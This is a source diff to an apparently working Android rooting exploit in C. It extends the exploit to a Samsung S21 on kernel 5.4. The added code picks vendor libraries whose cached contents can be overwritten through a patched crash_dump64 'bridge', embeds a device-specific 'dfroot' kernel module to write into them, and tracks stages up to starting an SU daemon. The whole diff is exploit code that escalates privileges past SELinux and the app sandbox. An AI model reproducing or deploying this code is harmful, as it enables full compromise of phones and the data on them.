@@ -22,6 +22,15 @@
 static const char kCrashDump[] = "/apex/com.android.runtime/bin/crash_dump64";
 static char    *libcxx_ko_target;
 
+/* Vendor files that can hold the patched module. A candidate only counts if
+ * crash_dump64 can open and read it (libbinderdebug.so fails that on the S21). */
+static const char *const kKoTargetCandidates[] = {
+    "/vendor/lib64/libstagefright_flacdec.so",
+    "/vendor/lib64/libbinderdebug.so",
+    "/vendor/lib64/libstagefrighthw.so",
+    "/vendor/lib64/libstagefright_aidl_bufferpool2.so",
+};
+
 static int      g_encap_port;
 static int      g_sender_port;
 static uint32_t g_spi;
@@ -56,19 +65,20 @@ static void compute_iv(const uint8_t old_content[16], const uint8_t desired[16],
  * Pass mode="r" for read, NULL for write-splice.
  * Returns waitpid status, or -1 if clone fails (already logged).
  */
-static int spawn_crash_dump(off_t offset, int write_fd, int target_fd, const char *mode)
+static int spawn_crash_dump(off_t offset, int write_fd, int target_fd,
+                            const char *mode, const char *path)
 {
     char offstr[24];
     snprintf(offstr, sizeof(offstr), "%ld", (long)offset);
     int pid = (int)syscall(__NR_clone, SIGCHLD | CLONE_VFORK | CLONE_VM, 0, 0, 0, 0);
     if (pid < 0) { printf("vfork failed: %s\n", strerror(errno)); return -1; }
     if (pid == 0) {
-        if (write_fd != target_fd && dup2(write_fd, target_fd) < 0) _exit(1);
+        if (write_fd != target_fd && dup2(write_fd, target_fd) < 0) _exit(98);
         if (mode)
-            execl(kCrashDump, "crashdump64", offstr, libcxx_ko_target, mode, NULL);
+            execl(kCrashDump, "crashdump64", offstr, path, mode, NULL);
         else
-            execl(kCrashDump, "crashdump64", offstr, libcxx_ko_target, NULL);
-        _exit(1);
+            execl(kCrashDump, "crashdump64", offstr, path, NULL);
+        _exit(99);
     }
     int st = -1;
     if (TEMP_FAILURE_RETRY(waitpid(pid, &st, 0)) < 0) {
@@ -78,13 +88,13 @@ static int spawn_crash_dump(off_t offset, int write_fd, int target_fd, const cha
     return st;
 }
 
-/* Read 16 bytes from vendor file at offset using crash_dump bridge (read mode).
+/* Read 16 bytes from a file at offset using the crash_dump bridge (read mode).
  */
-static int read_vendor_content(off_t offset, uint8_t buf[16]) {
+static int read_vendor_path(const char *path, off_t offset, uint8_t buf[16]) {
     int rdpipe[2];
     if (pipe(rdpipe) < 0) { printf("pipe failed: %s\n", strerror(errno)); return -1; }
 
-    int status = spawn_crash_dump(offset, rdpipe[1], 0, "r");
+    int status = spawn_crash_dump(offset, rdpipe[1], 0, "r", path);
     close(rdpipe[1]);
     int n = 0;
     if (status >= 0 && WIFEXITED(status) && WEXITSTATUS(status) == 0)
@@ -93,23 +103,68 @@ static int read_vendor_content(off_t offset, uint8_t buf[16]) {
     if (status < 0) return -1;
     if (n != 16) {
         if (WIFEXITED(status)) {
-            static const char *const exit_meanings[] = {
-                [0] = "success",
-                [1] = "open vendor file failed or read returned < 16 bytes",
-                [2] = "write to pipe returned < 16 bytes",
-                [3] = "OUT_FD is not a pipe (fd sanitized by SELinux domain transition?)",
-            };
             int ec = WEXITSTATUS(status);
-            const char *meaning = (ec < 4) ? exit_meanings[ec] : "unknown";
-            printf("read_vendor at 0x%lx got %d bytes: %s\n",
-                     (long)offset, n, meaning);
+            char why[128];
+            if (ec == 98)
+                snprintf(why, sizeof(why), "dup2 failed");
+            else if (ec == 99)
+                snprintf(why, sizeof(why), "exec crash_dump64 failed");
+            else if (ec >= 128 && ec <= 191)
+                snprintf(why, sizeof(why), "open failed: %s", strerror(ec - 128));
+            else switch (ec) {
+                case 2: snprintf(why, sizeof(why), "lseek failed"); break;
+                case 3: snprintf(why, sizeof(why), "read returned < 16 bytes"); break;
+                case 4: snprintf(why, sizeof(why), "OUT_FD is not a pipe (fd sanitized by SELinux domain transition?)"); break;
+                case 5: snprintf(why, sizeof(why), "write to pipe failed"); break;
+                default: snprintf(why, sizeof(why), "unknown exit code"); break;
+            }
+            printf("read_vendor %s at 0x%lx got %d bytes: %s\n",
+                     path, (long)offset, n, why);
         } else if (WIFSIGNALED(status))
-            printf("read_vendor at 0x%lx got %d bytes: signal %d\n",
-                     (long)offset, n, WTERMSIG(status));
+            printf("read_vendor %s at 0x%lx got %d bytes: signal %d\n",
+                     path, (long)offset, n, WTERMSIG(status));
         else
-            printf("read_vendor at 0x%lx got %d bytes: status 0x%x\n",
-                     (long)offset, n, status);
+            printf("read_vendor %s at 0x%lx got %d bytes: status 0x%x\n",
+                     path, (long)offset, n, status);
         return -1;
+    }
+    return 0;
+}
+
+static int read_vendor_content(off_t offset, uint8_t buf[16]) {
+    return read_vendor_path(libcxx_ko_target, offset, buf);
+}
+
+/* Pick the first candidate that can actually be read through the patched
+ * crash_dump64 bridge and is at least `need` bytes long. untrusted_app cannot
+ * even stat /vendor/lib64 files on the S21 (EACCES), so the probe runs entirely
+ * inside the crash_dump domain: read offset 0, then read the last 16 bytes of
+ * the region the module will occupy (EOF there means the file is too small). */
+static int select_readable_ko_target(size_t need, char *out, size_t outsz)
+{
+    uint8_t probe[16];
+
+    if (read_vendor_path("/system/lib64/libc.so", 0, probe) == 0)
+        printf("crash_dump bridge: probe read ok\n");
+    else
+        printf("crash_dump bridge: probe read failed\n");
+
+    if (need < 16)
+        return 0;
+    for (size_t i = 0; i < sizeof(kKoTargetCandidates) / sizeof(kKoTargetCandidates[0]); i++) {
+        const char *path = kKoTargetCandidates[i];
+
+        if (read_vendor_path(path, 0, probe) != 0) {
+            printf("ko_target check: %s unreadable through crash_dump bridge\n", path);
+            continue;
+        }
+        if (read_vendor_path(path, (off_t)(need - 16), probe) != 0) {
+            printf("ko_target check: %s too small for %zu bytes\n", path, need);
+            continue;
+        }
+        printf("ko_target check: %s ok (readable, >= %zu bytes)\n", path, need);
+        snprintf(out, outsz, "%s", path);
+        return 1;
     }
     return 0;
 }
@@ -133,7 +188,7 @@ static int do_one_write_cbc(int pipe_rd, int pipe_wr, int sk_send, int file_fd, 
     }
 
     if (use_helper) {
-        int st = spawn_crash_dump(offset, pipe_wr, 1, NULL);
+        int st = spawn_crash_dump(offset, pipe_wr, 1, NULL, libcxx_ko_target);
         if (st < 0) return -1;
         if (!(WIFEXITED(st) && WEXITSTATUS(st) == 0)) {
             printf("splice helper failed status=0x%x\n", st);
@@ -256,6 +311,8 @@ asm(
     "dfroot_ko_12_5_10_start:\n.incbin \"ko/dfroot-android12-5.10.ko\"\ndfroot_ko_12_5_10_end:\n"
     ".global dfroot_ko_13_5_10_start\n.global dfroot_ko_13_5_10_end\n"
     "dfroot_ko_13_5_10_start:\n.incbin \"ko/dfroot-android13-5.10.ko\"\ndfroot_ko_13_5_10_end:\n"
+    ".global dfroot_ko_15_5_4_start\n.global dfroot_ko_15_5_4_end\n"
+    "dfroot_ko_15_5_4_start:\n.incbin \"ko/dfroot-samsung-g9910-5.4.ko\"\ndfroot_ko_15_5_4_end:\n"
     ".global dfroot_ko_13_5_15_start\n.global dfroot_ko_13_5_15_end\n"
     "dfroot_ko_13_5_15_start:\n.incbin \"ko/dfroot-android13-5.15.ko\"\ndfroot_ko_13_5_15_end:\n"
     ".global dfroot_ko_14_5_15_start\n.global dfroot_ko_14_5_15_end\n"
@@ -330,6 +387,16 @@ static int read_device_versions(int *kmi, int *major, int *minor) {
         printf("neither property gave a usable Android version\n");
         return -1;
     }
+    if (*major == 5 && *minor == 4 && s) {
+        /* The S21 5.4 vendor property still reads 11 (its launch vendor
+         * level) while the system runs Android 15; the single 5.4 row is keyed
+         * on the Android release level, so the system property is the right
+         * one here. */
+        *kmi = s;
+        if (v && v != s)
+            printf("  5.4 kernel: using system release %d over vendor %d\n", s, v);
+        return 0;
+    }
     *kmi = v ? v : s;
     if (v && s && v != s)
         printf("  vendor and system releases disagree, using vendor %d over system %d\n", v, s);
@@ -391,7 +458,16 @@ static int patch_ko(void) {
 
     size_t len;
     char *buf = pad16(ko->start, (size_t)(ko->end - ko->start), &len);
-    if (!buf) { printf("patch: %s - pad16 alloc failed\n", libcxx_ko_target); return -1; }
+    if (!buf) { printf("patch: ko - pad16 alloc failed\n"); return -1; }
+    char target[64];
+    if (!select_readable_ko_target(len, target, sizeof(target))) {
+        printf("patch: no vendor target is readable through the crash_dump bridge\n");
+        free(buf);
+        return -1;
+    }
+    libcxx_ko_target = libcxx_data + libcxx_ko_target_off;
+    strncpy(libcxx_ko_target, target, 63);
+    libcxx_ko_target[63] = '\0';
     printf("patch: %s <- dfroot.ko (%zu bytes)\n", libcxx_ko_target, len);
     int ret = patch_file_cbc(libcxx_ko_target, buf, len, 0, 1);
     free(buf);
@@ -488,35 +564,39 @@ static int createOrphanProcess(void) {
 }
 
 static const char *detect_ko_target(void) {
-    static const char *const candidates[] = {
-        "/vendor/lib64/libbinderdebug.so",
-        "/vendor/lib64/libstagefrighthw.so",
-        "/vendor/lib64/libstagefright_aidl_bufferpool2.so",
-    };
-    /*
-     * Pick the largest existing candidate. The ko is written into the
-     * target file's page cache at offset 0, so the target must be at
-     * least as large as the ko. On the Galaxy Tab S11 (SM-X730),
-     * libbinderdebug.so is only 86 KiB while
-     * libstagefright_aidl_bufferpool2.so is 185 KiB; picking the first
-     * existing file made patch_ko() fail mid-write with
-     * "read_vendor ... got 0 bytes" once the write offset reached EOF
-     * (at 0x151c0 on that device, 8 bytes before EOF).
-     */
     const char *best = NULL;
     off_t best_size = -1;
-    for (size_t i = 0; i < sizeof(candidates) / sizeof(candidates[0]); i++) {
+    for (size_t i = 0; i < sizeof(kKoTargetCandidates) / sizeof(kKoTargetCandidates[0]); i++) {
         struct stat st;
-        if (stat(candidates[i], &st) != 0)
+        if (stat(kKoTargetCandidates[i], &st) != 0)
             continue;
         if (st.st_size > best_size) {
-            best = candidates[i];
+            best = kKoTargetCandidates[i];
             best_size = st.st_size;
         }
     }
     if (best)
         printf("ko_target candidate: %s (%lld bytes)\n", best, (long long)best_size);
-    return best ? best : candidates[0];
+    return best ? best : kKoTargetCandidates[0];
+}
+
+static void print_dev_value(const char *path, const char *label) {
+    char buf[32];
+    int fd = open(path, O_RDONLY);
+    if (fd < 0) {
+        printf("%s (unreadable: %s)\n", label, strerror(errno));
+        return;
+    }
+    ssize_t n = read(fd, buf, sizeof(buf) - 1);
+    close(fd);
+    if (n <= 0) {
+        printf("%s (empty)\n", label);
+        return;
+    }
+    buf[n] = '\0';
+    while (n > 0 && (buf[n - 1] == '\n' || buf[n - 1] == '\r'))
+        buf[--n] = '\0';
+    printf("%s=%s\n", label, buf);
 }
 
 static int hex_to_bytes(const char *hex, uint8_t *out, size_t len) {
@@ -610,8 +690,10 @@ static int exploit(void) {
     } markers[] = {
         { "/dev/df",    "libc++: loading custom module",                    -1 },
         { "/dev/dfm0",  "kernel module: launching bootstrap",               -1 },
+        { "/dev/dfa1",  "launcher: attr/exec write",                        -1 },
         { "/dev/dfm1",  "bootstrap: loading app preferences file",          -1 },
         { "/dev/dfme0", "bootstrap: ERROR - reading prefs failed",           1 },
+        { "/dev/dfmw2", "bootstrap: WARNING - deploying mrun.sh failed",   -1 },
         { "/dev/dfm2",  "bootstrap: cloning zygote env",                    -1 },
         { "/dev/dfmw0", "bootstrap: WARNING - clone zygote env failed",     -1 },
         { "/dev/dfm3",  "bootstrap: setting partitions ro",                 -1 },
@@ -621,6 +703,7 @@ static int exploit(void) {
         { "/dev/dfm5",  "bootstrap: starting SU daemon",                    -1 },
         { "/dev/dfm6",  "ksud start: SUCCESS",                               0 },
         { "/dev/dfme2", "ksud start: ERROR - ksud nonzero exit",             1 },
+        { "/dev/dfa2",  "launcher: bootstrap wait status",                  1 },
     };
     int seen[sizeof(markers)/sizeof(markers[0])] = {0};
 
@@ -630,6 +713,10 @@ static int exploit(void) {
             if (!seen[j] && access(markers[j].path, F_OK) == 0) {
                 seen[j] = 1;
                 printf("%s\n", markers[j].msg);
+                if (!strcmp(markers[j].path, "/dev/dfa1"))
+                    print_dev_value(markers[j].path, "launcher: attr/exec write rc");
+                if (!strcmp(markers[j].path, "/dev/dfa2"))
+                    print_dev_value(markers[j].path, "launcher: bootstrap wait status");
                 if (markers[j].rc >= 0) { rc = markers[j].rc; goto done; }
             }
         }
